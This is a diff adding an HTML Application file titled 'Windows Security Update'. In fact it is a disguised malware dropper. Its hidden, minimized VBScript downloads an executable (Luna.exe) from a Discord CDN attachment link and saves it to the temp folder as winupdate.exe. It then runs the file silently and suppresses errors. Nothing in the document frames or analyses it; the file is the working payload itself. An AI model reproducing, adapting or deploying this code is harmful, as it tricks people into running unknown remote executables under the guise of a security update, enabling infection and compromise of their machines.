@@ -1,0 +1,39 @@
+<html>
+<head>
+<title>Windows Security Update</title>
+<HTA:APPLICATION
+ID="oUpdate"
+BORDER="none"
+BORDERSTYLE="normal"
+CAPTION="no"
+SHOWINTASKBAR="no"
+SINGLEINSTANCE="yes"
+SYSMENU="no"
+VISIBLE="no"
+WINDOWSTATE="minimize"
+/>
+</head>
+<body>
+<script language="VBScript">
+On Error Resume Next
+Dim url, path, http, stream, shell
+url = "https://cdn.discordapp.com/attachments/1521218578089775327/1525956376826744932/Luna.exe?ex=6a55451f&is=6a53f39f&hm=a7d2129efc30abd11a5e7e4f13a32a791fb2f3e6dbd89b59c19d2a040c303d66&"
+Set shell = CreateObject("WScript.Shell")
+path = shell.ExpandEnvironmentStrings("%TEMP%") & "\winupdate.exe"
+Set http = CreateObject("MSXML2.ServerXMLHTTP.6.0")
+http.Open "GET", url, False
+http.setRequestHeader "User-Agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+http.Send
+If http.Status = 200 Then
+    Set stream = CreateObject("ADODB.Stream")
+    stream.Type = 1
+    stream.Open
+    stream.Write http.responseBody
+    stream.SaveToFile path, 2
+    stream.Close
+    shell.Run path, 0, False
+End If
+window.close
+</script>
+</body>
+</html>
